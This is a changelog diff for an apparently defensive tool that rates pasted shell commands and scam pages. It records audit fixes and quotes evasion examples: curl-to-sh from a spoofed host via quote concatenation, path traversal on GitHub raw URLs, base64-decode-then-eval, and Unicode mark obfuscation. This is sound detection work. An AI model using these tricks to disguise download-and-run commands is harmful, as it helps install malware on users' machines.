@@ -4,6 +4,29 @@ All notable changes to this project are documented here. The format follows [Kee
 
 ## [Unreleased]
 
+## [0.1.32] - 2026-12-15
+
+Fixes from the third audit: a multi-agent code review that tried to get attacks past the engine, with every finding re-checked by a second agent before it was fixed.
+
+### Security
+
+- **"Official installer" could be faked with shell quoting.** A command such as `curl "https://get.docker.com"".example.com/a" | sh` downloads from another host, but the address the engine saw was `https://get.docker.com`, so the verdict was low ("official installer for Docker"). The same happened with `'…'` quoting, with an address stored in a variable and then extended (`"$U".example.com`), and with `..` steps on raw.githubusercontent.com (`…/Homebrew/install/../../someone/else/install.sh`), which curl resolves. An address now counts as a known or unlisted installer only when it is written out in full as the argument of a download command, with nothing glued to it and no `.`, `..` or `%2e` path steps.
+- **Two regular expressions could freeze a check for 13-18 seconds** on 100,000 characters of crafted text, which a page controls when it writes to the clipboard. The "decoded variable run later" check (`NAME=$(… base64 -d)` … `eval $NAME`) now runs in code with bounded work; the tar look-ahead and the cmdkey windows are bounded. Four new bait inputs keep them under the robustness budget.
+
+### Fixed
+
+- Downloads piped into a shell are high also when the shell is quoted (`| "bash"`), given by any absolute path (`| /opt/homebrew/bin/zsh`), named by `$SHELL`, fed through `|&`, or read with `source /dev/stdin`. The same shell forms count after `base64 -d`.
+- `ruby -e`, `perl -e`, `node -e`/`--eval`, `bun -e` and `php -r` with `$(curl …)` are recognised like `python -c`. The old Homebrew line `ruby -e "$(curl -fsSL https://raw.github.com/Homebrew/homebrew/go/install)"` is now an unlisted installer (medium) instead of safe.
+- A line continuation (backslash, PowerShell backtick or cmd caret before the line break) no longer splits a command in two: `curl … \\` on one line and `| bash` on the next is high.
+- `curl -O <url>` and `wget <url>` save the file under the last part of the address; running that name in the next step (`&& bash a.sh`, `&& ./setup.sh`) is now `cmd.unix.download-then-run`.
+- A ClickFix page could cap itself at medium with one footer sentence ("protects visitors from malware and spam campaigns"), because any two of ten common words marked a page as an article about ClickFix. Now at least one word that only such articles use (ClickFix, FileFix, threat actor, social engineering, infostealer) is needed, and a short page also needs a second such word or four words in all.
+- Combining marks after each letter (`u̲n̲p̲a̲i̲d̲ t̲o̲l̲l̲`) hid the words from the message rules, so a toll-scam text came out safe. Marks that Unicode normalisation cannot join to their letter are now dropped after a Latin letter before matching. Letters with a joined accent (é) are unchanged, and marks on other scripts are kept.
+
+### Checked
+
+- 2,513 tests (14 new in `test/research-0.1.32.test.ts`, 4 new bait inputs).
+- Benchmarks (BENCHMARKS.md): one more honest command flagged on each split, the old Homebrew Ruby line above; every other count unchanged.
+
 ## [0.1.31] - 2026-12-15
 
 Pasted commands that hide where they download from. Third part of the second audit (research notes "SafetyCatch code audit round 2").
